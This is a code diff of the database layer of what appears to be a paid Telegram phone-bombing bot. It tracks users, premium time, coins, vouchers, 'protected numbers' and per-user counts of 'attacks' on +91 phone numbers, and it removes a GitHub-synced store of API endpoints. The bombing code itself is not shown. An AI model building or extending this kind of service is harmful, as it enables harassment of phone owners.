+            "UPDATE users SET premium_expiry = ?, referral_count = ? WHERE user_id = ?",
+            (new_expiry.isoformat(), new_ref_count, referrer_id),
+        )
         self._commit_and_sync(f"referral:{referrer_id}", immediate=True)
         self.log_activity(referrer_id, "REFERRAL_REWARD",
-                          f"Referred {referred_user_id} (+{REFERRAL_REWARD_HOURS}h)")
+                          f"Referred user {referred_user_id} (+{REFERRAL_REWARD_HOURS}h premium)")
         return {"referrer_id": referrer_id, "new_expiry": new_expiry, "referral_count": new_ref_count}
 
     def get_user(self, user_id):
-        c = self.conn.cursor()
-        c.execute("SELECT * FROM users WHERE user_id = ?", (user_id,))
-        return c.fetchone()
+        cursor = self.conn.cursor()
+        cursor.execute("SELECT * FROM users WHERE user_id = ?", (user_id,))
+        return cursor.fetchone()
 
     def get_all_user_ids(self):
-        c = self.conn.cursor()
-        c.execute("SELECT user_id FROM users WHERE is_banned = 0")
-        return [row["user_id"] for row in c.fetchall()]
+        cursor = self.conn.cursor()
+        cursor.execute("SELECT user_id FROM users WHERE is_banned = 0")
+        return [row["user_id"] for row in cursor.fetchall()]
 
     def get_banned_users(self):
-        c = self.conn.cursor()
-        c.execute("SELECT * FROM users WHERE is_banned = 1 ORDER BY created_at DESC")
-        return c.fetchall()
+        cursor = self.conn.cursor()
+        cursor.execute("SELECT user_id, username, first_name FROM users WHERE is_banned = 1")
+        return cursor.fetchall()
 
     def get_premium_users(self):
-        c = self.conn.cursor()
+        cursor = self.conn.cursor()
         now_iso = datetime.now().isoformat()
-        c.execute(
-            "SELECT * FROM users WHERE premium_expiry IS NOT NULL AND premium_expiry > ? "
-            "ORDER BY premium_expiry ASC",
+        cursor.execute(
+            "SELECT user_id, username, first_name, premium_expiry FROM users WHERE premium_expiry IS NOT NULL AND premium_expiry > ?",
             (now_iso,),
         )
-        return c.fetchall()
+        return cursor.fetchall()
 
     def get_stats(self):
-        c = self.conn.cursor()
-        total_users = c.execute("SELECT COUNT(*) FROM users").fetchone()[0]
-        banned_users = c.execute("SELECT COUNT(*) FROM users WHERE is_banned = 1").fetchone()[0]
-        total_attacks = c.execute("SELECT COALESCE(SUM(total_attacks), 0) FROM users").fetchone()[0]
-        protected_count = c.execute("SELECT COUNT(*) FROM protected_numbers").fetchone()[0]
-        channels_count = c.execute("SELECT COUNT(*) FROM force_channels").fetchone()[0]
-        total_coins = c.execute("SELECT COALESCE(SUM(coins), 0) FROM users").fetchone()[0]
-        voucher_count = c.execute("SELECT COUNT(*) FROM vouchers").fetchone()[0]
+        cursor = self.conn.cursor()
+        total_users = cursor.execute("SELECT COUNT(*) FROM users").fetchone()[0]
+        banned_users = cursor.execute("SELECT COUNT(*) FROM users WHERE is_banned = 1").fetchone()[0]
+        total_attacks = cursor.execute("SELECT COALESCE(SUM(total_attacks), 0) FROM users").fetchone()[0]
+        protected_count = cursor.execute("SELECT COUNT(*) FROM protected_numbers").fetchone()[0]
+        channels_count = cursor.execute("SELECT COUNT(*) FROM force_channels").fetchone()[0]
+        total_coins = cursor.execute("SELECT COALESCE(SUM(coins), 0) FROM users").fetchone()[0]
+        voucher_count = cursor.execute("SELECT COUNT(*) FROM vouchers").fetchone()[0]
         now_iso = datetime.now().isoformat()
-        active_premium = c.execute(
+        active_premium = cursor.execute(
             "SELECT COUNT(*) FROM users WHERE premium_expiry IS NOT NULL AND premium_expiry > ?",
             (now_iso,),
         ).fetchone()[0]
-        try:
-            api_count = len(api_db.get_enabled())
-        except Exception:
-            api_count = 0
         return {
             "total_users": total_users, "active_premium": active_premium,
             "banned_users": banned_users, "total_attacks": total_attacks,
             "protected_count": protected_count, "channels_count": channels_count,
             "total_coins": total_coins, "voucher_count": voucher_count,
-            "api_count": api_count,
         }
 
     @staticmethod
@@ -373,11 +1810,11 @@ class Database:
             return None
 
     def set_premium_days(self, user_id, days, extend=False):
-        c = self.conn.cursor()
-        c.execute("SELECT premium_expiry FROM users WHERE user_id = ?", (user_id,))
-        row = c.fetchone()
+        cursor = self.conn.cursor()
+        cursor.execute("SELECT premium_expiry FROM users WHERE user_id = ?", (user_id,))
+        row = cursor.fetchone()
         if not row:
-            c.execute("INSERT OR IGNORE INTO users (user_id) VALUES (?)", (user_id,))
+            cursor.execute("INSERT OR IGNORE INTO users (user_id) VALUES (?)", (user_id,))
             current_expiry = None
         else:
             current_expiry = self._parse_dt(row["premium_expiry"])
@@ -386,15 +1823,16 @@ class Database:
             expiry = current_expiry + timedelta(days=days)
         else:
             expiry = now + timedelta(days=days)
-        c.execute("UPDATE users SET premium_expiry = ? WHERE user_id = ?",
-                  (expiry.isoformat(), user_id))
+        cursor.execute("UPDATE users SET premium_expiry = ? WHERE user_id = ?",
+                       (expiry.isoformat(), user_id))
         self._commit_and_sync(f"grant_premium:{user_id}:{days}d", immediate=True)
-        self.log_activity(user_id, "PREMIUM_GRANTED", f"{days}d -> {expiry.strftime('%Y-%m-%d %H:%M')}")
+        self.log_activity(user_id, "PREMIUM_GRANTED",
+                          f"{days} days -> {expiry.strftime('%Y-%m-%d %H:%M')}")
         return expiry
 
     def revoke_premium(self, user_id):
-        c = self.conn.cursor()
-        c.execute("UPDATE users SET premium_expiry = NULL WHERE user_id = ?", (user_id,))
+        cursor = self.conn.cursor()
+        cursor.execute("UPDATE users SET premium_expiry = NULL WHERE user_id = ?", (user_id,))
         self._commit_and_sync(f"revoke_premium:{user_id}", immediate=True)
         self.log_activity(user_id, "PREMIUM_REVOKED", "Access removed by admin")
 
@@ -407,96 +1845,80 @@ class Database:
             return exp
         return None
 
-    def is_premium(self, user_id) -> bool:
+    def is_premium(self, user_id):
         return self.get_premium_expiry(user_id) is not None
 
     def set_ban_status(self, user_id, banned):
-        c = self.conn.cursor()
-        c.execute("INSERT OR IGNORE INTO users (user_id) VALUES (?)", (user_id,))
-        c.execute("UPDATE users SET is_banned = ? WHERE user_id = ?",
-                  (1 if banned else 0, user_id))
+        cursor = self.conn.cursor()
+        cursor.execute("INSERT OR IGNORE INTO users (user_id) VALUES (?)", (user_id,))
+        cursor.execute("UPDATE users SET is_banned = ? WHERE user_id = ?",
+                       (1 if banned else 0, user_id))
         self._commit_and_sync(f"ban_status:{user_id}:{banned}", immediate=True)
         self.log_activity(user_id, "USER_BANNED" if banned else "USER_UNBANNED", f"status={banned}")
 
-    def is_banned(self, user_id) -> bool:
+    def is_banned(self, user_id):
         row = self.get_user(user_id)
         return bool(row and row["is_banned"] == 1)
 
-    def set_user_powers(self, user_id, powers: list):
-        c = self.conn.cursor()
-        c.execute("INSERT OR IGNORE INTO users (user_id) VALUES (?)", (user_id,))
-        c.execute("UPDATE users SET allowed_powers = ? WHERE user_id = ?",
-                  (json.dumps(powers), user_id))
-        self._commit_and_sync(f"user_powers:{user_id}", immediate=True)
-        self.log_activity(user_id, "POWERS_UPDATED", ",".join(powers))
-
-    def get_user_powers(self, user_id) -> list:
-        row = self.get_user(user_id)
-        if not row:
-            return ["100"]
-        val = row["allowed_powers"] if "allowed_powers" in row.keys() else None
-        if not val:
-            return ["100"]
-        try:
-            return json.loads(val)
-        except Exception:
-            return ["100"]
-
-    # ---- Coins --------------------------------------------------------
-    def get_coins(self, user_id) -> int:
+    # ============ COINS ============
+    def get_coins(self, user_id):
         row = self.get_user(user_id)
         return int(row["coins"] or 0) if row else 0
 
-    def add_coins(self, user_id, amount, reason="coin_add") -> int:
-        c = self.conn.cursor()
-        c.execute("INSERT OR IGNORE INTO users (user_id) VALUES (?)", (user_id,))
-        c.execute("UPDATE users SET coins = COALESCE(coins, 0) + ? WHERE user_id = ?",
-                  (amount, user_id))
+    def add_coins(self, user_id, amount, reason="coin_add"):
+        cursor = self.conn.cursor()
+        cursor.execute("INSERT OR IGNORE INTO users (user_id) VALUES (?)", (user_id,))
+        cursor.execute("UPDATE users SET coins = COALESCE(coins, 0) + ? WHERE user_id = ?",
+                       (amount, user_id))
         self._commit_and_sync(f"{reason}:{user_id}:{amount}", immediate=True)
         self.log_activity(user_id, "COINS_ADDED", f"+{amount} ({reason})")
         return self.get_coins(user_id)
 
-    def deduct_coins(self, user_id, amount) -> bool:
-        c = self.conn.cursor()
-        c.execute("SELECT coins FROM users WHERE user_id = ?", (user_id,))
-        row = c.fetchone()
+    def deduct_coins(self, user_id, amount):
+        cursor = self.conn.cursor()
+        cursor.execute("SELECT coins FROM users WHERE user_id = ?", (user_id,))
+        row = cursor.fetchone()
         if not row or int(row["coins"] or 0) < amount:
             return False
-        c.execute("UPDATE users SET coins = coins - ? WHERE user_id = ? AND coins >= ?",
-                  (amount, user_id, amount))
-        if c.rowcount == 0:
+        cursor.execute(
+            "UPDATE users SET coins = coins - ? WHERE user_id = ? AND coins >= ?",
+            (amount, user_id, amount),
+        )
+        if cursor.rowcount == 0:
             self.conn.rollback()
             return False
         self._commit_and_sync(f"coin_deduct:{user_id}:{amount}", immediate=True)
         self.log_activity(user_id, "COINS_DEDUCTED", f"-{amount}")
         return True
 
-    # ---- Daily Gift ---------------------------------------------------
-    def can_claim_daily_gift(self, user_id) -> bool:
+    # ============ DAILY GIFT ============
+    def can_claim_daily_gift(self, user_id):
         row = self.get_user(user_id)
         if not row:
             return True
-        return row["last_daily_gift"] != datetime.now().strftime("%Y-%m-%d")
-
-    def claim_daily_gift(self, user_id, amount=DAILY_GIFT_COINS) -> int:
-        c = self.conn.cursor()
         today = datetime.now().strftime("%Y-%m-%d")
-        c.execute("INSERT OR IGNORE INTO users (user_id) VALUES (?)", (user_id,))
-        c.execute("UPDATE users SET coins = COALESCE(coins, 0) + ?, last_daily_gift = ? WHERE user_id = ?",
-                  (amount, today, user_id))
+        return row["last_daily_gift"] != today
+
+    def claim_daily_gift(self, user_id, amount=DAILY_GIFT_COINS):
+        cursor = self.conn.cursor()
+        today = datetime.now().strftime("%Y-%m-%d")
+        cursor.execute("INSERT OR IGNORE INTO users (user_id) VALUES (?)", (user_id,))
+        cursor.execute(
+            "UPDATE users SET coins = COALESCE(coins, 0) + ?, last_daily_gift = ? WHERE user_id = ?",
+            (amount, today, user_id),
+        )
         self._commit_and_sync(f"daily_gift:{user_id}:{amount}", immediate=True)
-        self.log_activity(user_id, "DAILY_GIFT", f"+{amount}")
+        self.log_activity(user_id, "DAILY_GIFT_CLAIMED", f"+{amount} coins")
         return self.get_coins(user_id)
 
-    # ---- Vouchers -----------------------------------------------------
+    # ============ VOUCHERS ============
     def create_voucher(self, coins, uses, expiry_date, admin_id):
-        c = self.conn.cursor()
+        cursor = self.conn.cursor()
         for _ in range(10):
             code = generate_voucher_code()
             try:
-                c.execute(
-                    "INSERT INTO vouchers (code, coins, uses_left, expiry_date, created_by) "
-                    "VALUES (?, ?, ?, ?, ?)",
+                cursor.execute(
+                    "INSERT INTO vouchers (code, coins, uses_left, expiry_date, created_by) VALUES (?, ?, ?, ?, ?)",
                     (code, coins, uses, expiry_date, admin_id),
                 )
                 self._commit_and_sync(f"voucher_create:{code}:{coins}:{uses}", immediate=True)
@@ -508,71 +1930,74 @@ class Database:
 
     def get_voucher(self, code):
         code = code.strip().upper()
-        c = self.conn.cursor()
-        c.execute("SELECT * FROM vouchers WHERE code = ?", (code,))
-        return c.fetchone()
+        cursor = self.conn.cursor()
+        cursor.execute("SELECT * FROM vouchers WHERE code = ?", (code,))
+        return cursor.fetchone()
 
     def redeem_voucher(self, code, user_id):
         code = code.strip().upper()
-        c = self.conn.cursor()
-        c.execute("SELECT * FROM vouchers WHERE code = ?", (code,))
-        v = c.fetchone()
+        cursor = self.conn.cursor()
+        cursor.execute("SELECT * FROM vouchers WHERE code = ?", (code,))
+        v = cursor.fetchone()
         if not v:
             return {"error": "not_found"}
         if v["expiry_date"]:
             try:
-                if datetime.fromisoformat(v["expiry_date"]) < datetime.now():
+                exp = datetime.fromisoformat(v["expiry_date"])
+                if exp < datetime.now():
                     return {"error": "expired"}
             except ValueError:
                 pass
         if int(v["uses_left"] or 0) <= 0:
             return {"error": "used_up"}
-        c.execute("SELECT 1 FROM voucher_redemptions WHERE voucher_code = ? AND user_id = ?",
-                  (code, user_id))
-        if c.fetchone():
+        cursor.execute("SELECT 1 FROM voucher_redemptions WHERE voucher_code = ? AND user_id = ?",
+                       (code, user_id))
+        if cursor.fetchone():
             return {"error": "already_redeemed"}
-        c.execute("UPDATE vouchers SET uses_left = uses_left - 1 WHERE code = ? AND uses_left > 0",
-                  (code,))
-        if c.rowcount == 0:
+        cursor.execute("UPDATE vouchers SET uses_left = uses_left - 1 WHERE code = ? AND uses_left > 0",
+                       (code,))
+        if cursor.rowcount == 0:
             self.conn.rollback()
             return {"error": "used_up"}
-        c.execute("INSERT INTO voucher_redemptions (voucher_code, user_id) VALUES (?, ?)",
-                  (code, user_id))
-        c.execute("UPDATE users SET coins = COALESCE(coins, 0) + ? WHERE user_id = ?",
-                  (v["coins"], user_id))
+        cursor.execute("INSERT INTO voucher_redemptions (voucher_code, user_id) VALUES (?, ?)",
+                       (code, user_id))
+        cursor.execute("UPDATE users SET coins = COALESCE(coins, 0) + ? WHERE user_id = ?",
+                       (v["coins"], user_id))
         self._commit_and_sync(f"voucher_redeem:{code}:{user_id}:{v['coins']}", immediate=True)
-        self.log_activity(user_id, "VOUCHER_REDEEMED", f"{code} +{v['coins']}")
+        self.log_activity(user_id, "VOUCHER_REDEEMED", f"code={code} coins={v['coins']}")
         return {"success": True, "coins": int(v["coins"])}
 
     def delete_voucher(self, code):
         code = code.strip().upper()
-        c = self.conn.cursor()
-        c.execute("DELETE FROM vouchers WHERE code = ?", (code,))
-        deleted = c.rowcount > 0
+        cursor = self.conn.cursor()
+        cursor.execute("DELETE FROM vouchers WHERE code = ?", (code,))
+        deleted = cursor.rowcount > 0
         if deleted:
             self._commit_and_sync(f"voucher_delete:{code}", immediate=True)
-            self.log_activity(ADMIN_ID, "VOUCHER_DELETED", code)
+            self.log_activity(ADMIN_ID, "VOUCHER_DELETED", f"code={code}")
         else:
             self.conn.commit()
         return deleted
 
     def list_vouchers(self):
-        c = self.conn.cursor()
-        c.execute("SELECT * FROM vouchers ORDER BY created_at DESC")
-        return c.fetchall()
+        cursor = self.conn.cursor()
+        cursor.execute("SELECT * FROM vouchers ORDER BY created_at DESC")
+        return cursor.fetchall()
 
-    # ---- Protected numbers -------------------------------------------
+    # ============ PROTECTED NUMBERS ============
     def protect_number(self, phone, admin_id, reason="Protected by Admin"):
-        c = self.conn.cursor()
-        c.execute("INSERT OR REPLACE INTO protected_numbers (phone, added_by, reason) VALUES (?, ?, ?)",
-                  (phone, admin_id, reason))
+        cursor = self.conn.cursor()
+        cursor.execute(
+            "INSERT OR REPLACE INTO protected_numbers (phone, added_by, reason) VALUES (?, ?, ?)",
+            (phone, admin_id, reason),
+        )
         self._commit_and_sync(f"protect_number:{phone}", immediate=True)
         self.log_activity(admin_id, "NUMBER_PROTECTED", f"+91 {phone} ({reason})")
 
     def unprotect_number(self, phone, admin_id):
-        c = self.conn.cursor()
-        c.execute("DELETE FROM protected_numbers WHERE phone = ?", (phone,))
-        deleted = c.rowcount > 0
+        cursor = self.conn.cursor()
+        cursor.execute("DELETE FROM protected_numbers WHERE phone = ?", (phone,))
+        deleted = cursor.rowcount > 0
         if deleted:
             self._commit_and_sync(f"unprotect_number:{phone}", immediate=True)
             self.log_activity(admin_id, "NUMBER_UNPROTECTED", f"+91 {phone}")
@@ -580,28 +2005,30 @@ class Database:
             self.conn.commit()
         return deleted
 
-    def is_number_protected(self, phone) -> bool:
-        c = self.conn.cursor()
-        c.execute("SELECT 1 FROM protected_numbers WHERE phone = ?", (phone,))
-        return c.fetchone() is not None
+    def is_number_protected(self, phone):
+        cursor = self.conn.cursor()
+        cursor.execute("SELECT 1 FROM protected_numbers WHERE phone = ?", (phone,))
+        return cursor.fetchone() is not None
 
     def get_protected_numbers(self):
-        c = self.conn.cursor()
-        c.execute("SELECT * FROM protected_numbers ORDER BY created_at DESC")
-        return c.fetchall()
+        cursor = self.conn.cursor()
+        cursor.execute("SELECT * FROM protected_numbers ORDER BY created_at DESC")
+        return cursor.fetchall()
 
-    # ---- Force channels ----------------------------------------------
+    # ============ FORCE CHANNELS ============
     def add_force_channel(self, chat_id, title="", invite_link=""):
-        c = self.conn.cursor()
-        c.execute("INSERT OR REPLACE INTO force_channels (chat_id, title, invite_link) VALUES (?, ?, ?)",
-                  (str(chat_id).strip(), title.strip(), invite_link.strip()))
+        cursor = self.conn.cursor()
+        cursor.execute(
+            "INSERT OR REPLACE INTO force_channels (chat_id, title, invite_link) VALUES (?, ?, ?)",
+            (str(chat_id).strip(), title.strip(), invite_link.strip()),
+        )
         self._commit_and_sync(f"add_channel:{chat_id}", immediate=True)
         self.log_activity(ADMIN_ID, "FORCE_CHANNEL_ADD", f"{chat_id} ({title})")
 
     def remove_force_channel(self, chat_id):
-        c = self.conn.cursor()
-        c.execute("DELETE FROM force_channels WHERE chat_id = ?", (str(chat_id).strip(),))
-        deleted = c.rowcount > 0
+        cursor = self.conn.cursor()
+        cursor.execute("DELETE FROM force_channels WHERE chat_id = ?", (str(chat_id).strip(),))
+        deleted = cursor.rowcount > 0
         if deleted:
             self._commit_and_sync(f"remove_channel:{chat_id}", immediate=True)
             self.log_activity(ADMIN_ID, "FORCE_CHANNEL_REMOVE", str(chat_id))
@@ -610,403 +2037,46 @@ class Database:
         return deleted
 
     def get_force_channels(self):
-        c = self.conn.cursor()
-        c.execute("SELECT * FROM force_channels ORDER BY id ASC")
-        return c.fetchall()
+        cursor = self.conn.cursor()
+        cursor.execute("SELECT * FROM force_channels ORDER BY id ASC")
+        return cursor.fetchall()
 
+    # ============ ATTACK RECORDING ============
     def record_attack_start(self, user_id, phone, duration, mode_label):
         today_str = datetime.now().strftime("%Y-%m-%d")
-        c = self.conn.cursor()
-        c.execute(
-            "UPDATE users SET total_attacks = COALESCE(total_attacks, 0) + 1, "
-            "daily_attacks = COALESCE(daily_attacks, 0) + 1, daily_attack_date = ? "
-            "WHERE user_id = ?",
+        cursor = self.conn.cursor()
+        cursor.execute(
+            """UPDATE users SET total_attacks = COALESCE(total_attacks, 0) + 1,
+               daily_attacks = COALESCE(daily_attacks, 0) + 1,
+               daily_attack_date = ? WHERE user_id = ?""",
             (today_str, user_id),
         )
-        self._commit_and_sync(f"attack_start:{user_id}", immediate=False)
+        self._commit_and_sync(f"attack_start:{user_id}")
         self.log_activity(user_id, "ATTACK_STARTED", f"+91 {phone} | {duration}m | {mode_label}")
 
-    def get_all_apis_legacy(self):
-        c = self.conn.cursor()
-        c.execute("SELECT * FROM api_pool ORDER BY id ASC")
-        return c.fetchall()
-
-    def dump_db_as_text(self) -> str:
-        lines = []
-        bar = "=" * 80
-        lines.append(bar)
-        lines.append("STALLION PREMIUM DATABASE SNAPSHOT")
-        lines.append(bar)
-        lines.append(f"Generated:   {datetime.now().isoformat()}")
-        lines.append(f"DB File:     {self.db_path}")
-        lines.append("")
-
-        tables = [
-            "users", "protected_numbers", "force_channels",
-            "vouchers", "voucher_redemptions", "settings", "activity_logs",
-        ]
-        c = self.conn.cursor()
-
-        for table in tables:
-            lines.append(bar)
-            lines.append(f"TABLE: {table}")
-            lines.append(bar)
-            try:
-                c.execute(f"SELECT * FROM {table}")
-                columns = [d[0] for d in c.description]
-                rows = c.fetchall()
-                lines.append(f"Columns ({len(columns)}): {', '.join(columns)}")
-                lines.append(f"Rows: {len(rows)}")
-                lines.append("-" * 80)
-                if not rows:
-                    lines.append("(empty table)")
-                    lines.append("")
-                    continue
-                for idx, row in enumerate(rows, 1):
-                    lines.append(f"Row #{idx}")
-                    for col, val in zip(columns, row):
-                        if val is None:
-                            val_str = "(null)"
-                        elif isinstance(val, bytes):
-                            val_str = f"<binary {len(val)} bytes>"
-                        else:
-                            val_str = str(val)
-                        if "\n" in val_str:
-                            val_str = val_str.replace("\n", "\\n")
-                        lines.append(f"    {col}: {val_str}")
-                    lines.append("")
-            except Exception as e:
-                lines.append(f"[ERROR reading {table}: {e}]")
-                lines.append("")
-        return "\n".join(lines)
-
-
-# ==========================================
-# 🔌 API DATABASE (separate JSON file: apis_data.json)
-# ==========================================
-class APIDatabase:
-    def __init__(self, path: str = API_DATA_FILE):
-        self.path = path
-        self.apis = []
-        self.load()
-
-    def load(self):
-        if os.path.exists(self.path):
-            try:
-                with open(self.path, "r", encoding="utf-8") as f:
-                    data = json.load(f)
-                if isinstance(data, dict):
-                    self.apis = data.get("apis", [])
-                elif isinstance(data, list):
-                    self.apis = data
-                else:
-                    self.apis = []
-                logger.info(f"Loaded {len(self.apis)} APIs from {self.path}")
-            except Exception as e:
-                logger.error(f"Failed to load API JSON: {e}")
-                self.apis = []
-        else:
-            self.apis = []
-
-    def save(self) -> bool:
+    # ============ DB DUMP ============
+    def get_dump(self) -> str:
         try:
-            folder = os.path.dirname(self.path)
-            if folder:
-                os.makedirs(folder, exist_ok=True)
-            with open(self.path, "w", encoding="utf-8") as f:
-                json.dump({
-                    "apis": self.apis,
-                    "updated_at": datetime.now().isoformat(),
-                    "total": len(self.apis),
-                    "enabled": len([a for a in self.apis if a.get("enabled", True)]),
-                }, f, indent=2, ensure_ascii=False)
-            return True
+            return "\n".join(self.conn.iterdump())
         except Exception as e:
-            logger.error(f"Failed to save API JSON: {e}")
-            return False
+            return f"-- Dump failed: {e}"
 
-    def _next_id(self) -> int:
-        if not self.apis:
-            return 1
-        return max((int(a.get("id", 0)) for a in self.apis), default=0) + 1
+    # ============ API STATUS ============
+    def save_api_status(self, name, url, working, status_code, error, latency_ms):
+        cursor = self.conn.cursor()
+        cursor.execute(
+            """INSERT OR REPLACE INTO api_status
+               (name, url, working, status_code, error, latency_ms, checked_at)
+               VALUES (?, ?, ?, ?, ?, ?, ?)""",
+            (name, url, 1 if working else 0, status_code, error, latency_ms,
+             datetime.now().isoformat()),
+        )
+        self.conn.commit()
 
-    def add(self, name, url, method="GET", headers=None, body=None) -> int:
-        api_id = self._next_id()
-        api = {
-            "id": api_id,
-            "name": name or f"API-{api_id}",
-            "url": url,
-            "method": (method or "GET").upper(),
-            "headers": headers,
-            "body": body,
-            "enabled": True,
-            "last_status": None,
-            "last_latency": None,
-            "created_at": datetime.now().isoformat(),
-        }
-        self.apis.append(api)
-        self.save()
-        self._trigger_sync(f"api_file:add:{api_id}")
-        return api_id
-
-    def delete(self, api_id) -> bool:
-        before = len(self.apis)
-        self.apis = [a for a in self.apis if int(a.get("id", -1)) != int(api_id)]
-        if len(self.apis) < before:
-            self.save()
-            self._trigger_sync(f"api_file:del:{api_id}")
-            return True
-        return False
-
-    def get(self, api_id):
-        for a in self.apis:
-            if int(a.get("id", -1)) == int(api_id):
-                return a
-        return None
-
-    def get_all(self):
-        return list(self.apis)
-
-    def get_enabled(self):
-        return [a for a in self.apis if a.get("enabled", True)]
-
-    def get_broken(self):
-        return [a for a in self.apis if not a.get("enabled", True)]
-
-    def update_status(self, api_id, enabled=None, status=None, latency=None, save=True) -> bool:
-        for a in self.apis:
-            if int(a.get("id", -1)) == int(api_id):
-                if enabled is not None:
-                    a["enabled"] = bool(enabled)
-                if status is not None:
-                    a["last_status"] = str(status)
-                if latency is not None:
-                    a["last_latency"] = int(latency)
-                if save:
-                    self.save()
-                return True
-        return False
-
-    def clear(self):
-        self.apis = []
-        self.save()
-        self._trigger_sync("api_file:clear")
-
-    def get_stats(self) -> dict:
-        return {
-            "total": len(self.apis),
-            "enabled": len(self.get_enabled()),
-            "broken": len(self.get_broken()),
-        }
-
-    def _trigger_sync(self, reason: str):
-        try:
-            loop = asyncio.get_running_loop()
-            loop.create_task(_sync_api_file_to_github())
-        except RuntimeError:
-            logger.debug(f"API sync deferred (no running loop): {reason}")
-
-    def dump_as_text(self) -> str:
-        bar = "=" * 80
-        lines = [bar, "STALLION API DATABASE SNAPSHOT", bar]
-        lines.append(f"Generated:     {datetime.now().isoformat()}")
-        lines.append(f"JSON File:     {self.path}")
-        lines.append(f"Total APIs:    {len(self.apis)}")
-        lines.append(f"Enabled APIs:  {len(self.get_enabled())}")
-        lines.append("")
-        if not self.apis:
-            lines.append("(no APIs configured)")
-            return "\n".join(lines)
-        for i, api in enumerate(self.apis, 1):
-            lines.append("-" * 80)
-            lines.append(f"API #{i} — {api.get('name', 'unnamed')}")
-            lines.append("-" * 80)
-            lines.append(f"    ID:            {api.get('id')}")
-            lines.append(f"    Name:          {api.get('name')}")
-            lines.append(f"    URL:           {api.get('url')}")
-            lines.append(f"    Method:        {api.get('method', 'GET')}")
-            lines.append(f"    Enabled:       {api.get('enabled', True)}")
-            if api.get("headers") is not None:
-                lines.append(f"    Headers:       {json.dumps(api['headers'], ensure_ascii=False)}")
-            if api.get("body") is not None:
-                lines.append(f"    Body:          {json.dumps(api['body'], ensure_ascii=False)}")
-            lines.append(f"    Last Status:   {api.get('last_status')}")
-            lines.append(f"    Last Latency:  {api.get('last_latency')}")
-            lines.append(f"    Created:       {api.get('created_at')}")
-            lines.append("")
-        return "\n".join(lines)
-
-
-# ==========================================
-# ☁️ GITHUB SYNC HELPERS FOR apis_data.json
-# ==========================================
-def _get_gh_token():
-    for attr in ("GH_TOKEN", "GITHUB_TOKEN", "TOKEN", "_token", "_gh_token", "_GH_TOKEN"):
-        v = getattr(hosting, attr, None)
-        if isinstance(v, str) and v:
-            return v
-    for var in ("GH_TOKEN", "GITHUB_TOKEN", "GITHUB_PAT"):
-        v = os.getenv(var)
-        if v:
-            return v
-    return None
-
-
-def _get_gh_repo():
-    v = getattr(hosting, "GH_REPO", None)
-    if v:
-        return v
-    return os.getenv("GH_REPO") or os.getenv("GITHUB_REPO") or ""
-
-
-def _get_gh_branch():
-    v = getattr(hosting, "GH_BRANCH", None)
-    if v:
-        return v
-    return os.getenv("GH_BRANCH") or os.getenv("GITHUB_BRANCH") or "main"
-
-
-def _get_api_gh_path():
-    if os.getenv("API_GH_PATH"):
-        return os.getenv("API_GH_PATH")
-    try:
-        main_path = hosting._resolve_gh_path()
-        if main_path and "/" in main_path:
-            folder = main_path.rsplit("/", 1)[0]
-            return f"{folder}/{API_GH_PATH_DEFAULT}"
-    except Exception:
-        pass
-    return API_GH_PATH_DEFAULT
-
-
-async def _sync_api_file_to_github() -> bool:
-    token = _get_gh_token()
-    repo = _get_gh_repo()
-    branch = _get_gh_branch()
-    gh_path = _get_api_gh_path()
-
-    if not token or not repo:
-        logger.debug("API file sync skipped (no GitHub credentials)")
-        return False
-
-    if not os.path.exists(API_DATA_FILE):
-        logger.debug("API JSON file not on disk yet, skipping sync")
-        return False
-
-    try:
-        with open(API_DATA_FILE, "rb") as f:
-            content = f.read()
-    except Exception as e:
-        logger.error(f"Read API JSON failed: {e}")
-        return False
-
-    content_b64 = base64.b64encode(content).decode("ascii")
-    url = f"https://api.github.com/repos/{repo}/contents/{gh_path}"
-    headers = {
-        "Authorization": f"Bearer {token}",
-        "Accept": "application/vnd.github+json",
-        "X-GitHub-Api-Version": "2022-11-28",
-    }
-
-    try:
-        async with aiohttp.ClientSession() as session:
-            sha = None
-            async with session.get(url, headers=headers, params={"ref": branch}) as resp:
-                if resp.status == 200:
-                    data = await resp.json()
-                    sha = data.get("sha")
-
-            payload = {
-                "message": f"chore(api-data): sync {gh_path} — {datetime.now().strftime('%Y-%m-%d %H:%M:%S')}",
-                "content": content_b64,
-                "branch": branch,
-            }
-            if sha:
-                payload["sha"] = sha
-
-            async with session.put(url, headers=headers, json=payload) as resp:
-                if resp.status in (200, 201):
-                    logger.info(f"✅ API file synced to GitHub: {repo}/{gh_path}")
-                    return True
-                body = await resp.text()
-                logger.warning(f"GitHub API file push failed: {resp.status} — {body[:200]}")
-                return False
-    except Exception as e:
-        logger.error(f"GitHub API file sync error: {e}")
-        return False
-
-
-async def _pull_api_file_from_github() -> bool:
-    token = _get_gh_token()
-    repo = _get_gh_repo()
-    branch = _get_gh_branch()
-    gh_path = _get_api_gh_path()
-
-    if not token or not repo:
-        logger.info("GitHub API file pull skipped (no credentials)")
-        return False
-
-    url = f"https://api.github.com/repos/{repo}/contents/{gh_path}"
-    headers = {
-        "Authorization": f"Bearer {token}",
-        "Accept": "application/vnd.github+json",
-    }
-
-    try:
-        async with aiohttp.ClientSession() as session:
-            async with session.get(url, headers=headers, params={"ref": branch}) as resp:
-                if resp.status == 404:
-                    logger.info(f"No remote API file at {gh_path} yet (normal on first run)")
-                    return False
-                if resp.status != 200:
-                    logger.warning(f"GitHub API file pull returned {resp.status}")
-                    return False
-                data = await resp.json()
-                content_b64 = data.get("content", "")
-                if not content_b64:
-                    return False
-                content = base64.b64decode(content_b64)
-
-                remote_updated = None
-                try:
-                    j = json.loads(content)
-                    if isinstance(j, dict):
-                        remote_updated = j.get("updated_at")
-                except Exception:
-                    pass
-
-                local_updated = None
-                if os.path.exists(API_DATA_FILE):
-                    try:
-                        with open(API_DATA_FILE, "r", encoding="utf-8") as f:
-                            lj = json.load(f)
-                            if isinstance(lj, dict):
-                                local_updated = lj.get("updated_at")
-                    except Exception:
-                        pass
-
-                should_write = False
-                if not os.path.exists(API_DATA_FILE):
-                    should_write = True
-                elif remote_updated and local_updated:
-                    try:
-                        if datetime.fromisoformat(remote_updated) > datetime.fromisoformat(local_updated):
-                            should_write = True
-                    except Exception:
-                        should_write = True
-                elif remote_updated and not local_updated:
-                    should_write = True
-
-                if should_write:
-                    with open(API_DATA_FILE, "wb") as f:
-                        f.write(content)
-                    logger.info(f"✅ Pulled API JSON from GitHub ({len(content)} bytes)")
-                    return True
-                logger.info("Local API JSON is up-to-date (remote not newer)")
-                return False
-    except Exception as e:
-        logger.error(f"GitHub API file pull error: {e}")
-        return False
+    def get_api_status(self):
+        cursor = self.conn.cursor()
+        cursor.execute("SELECT * FROM api_status ORDER BY working DESC, name ASC")
+        return cursor.fetchall()
 
 
